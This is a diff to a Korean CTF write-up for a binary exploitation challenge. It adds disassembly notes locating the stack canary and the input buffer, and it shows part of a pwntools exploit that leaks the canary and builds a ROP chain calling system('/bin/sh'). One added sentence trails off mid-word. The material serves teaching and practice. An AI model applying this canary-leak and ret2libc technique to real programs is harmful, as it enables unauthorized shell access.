@@ -18,7 +18,10 @@ PIE, Full RELRO를 제외한 보호 기법들이 걸려있다.
 libc 베이스 주소와 libc에서 system() 함수의 오프셋을 구해 더하면 system() 함수의 주소를 알 수 있고, “/bin/sh” 문자열도 검색하여 베이스 주소와 더하면 스택의 주소를 알 수 있다.
 해당 주소들과 가젯들을 이용하여 system(”/bin/sh”)로 쉘을 실행할 수 있다.
 # Exploit
-<empty-block/>
+![disass canary](b08c3c5bee.png)
+위 코드는 카나리를 스택에 넣는 과정으로, `rbp-0x8` 위치에 넣은 것을 알 수 있다.
+![disass input buf](5be831229d.png)
+위 코드는 read() 함수를 통해 버퍼에 값을 넣는 코드로, `rbp-0x40`에 입력 값을 넣어 buf의 위치는 `rbp-0x40`인 것을 알 수 있다.
 ```python
 from pwn import *
 
@@ -58,7 +61,7 @@ payload2 = (b'A'*0x38)+canary+(b'A'*0x8)+pop_rdi_ret+binsh_addr+ret+system_addr
 p.sendlineafter(b'Buf: ', payload2)
 p.interactive()
 ```
-위 코드는 맨 처음 카나리를 릭하고, 릭 한 카나리를 이용하여 
+따라서 buf와 카나리 사이의 값은 0x38로 버퍼를 채워 출력 값의 노출된 카나리를 릭하여 두 번째 입력에서는 bof, 카나리를 이용하여 puu
 ![](c1f9a380a4.png)
 플래그를 얻을 수 있다.
 # Notes
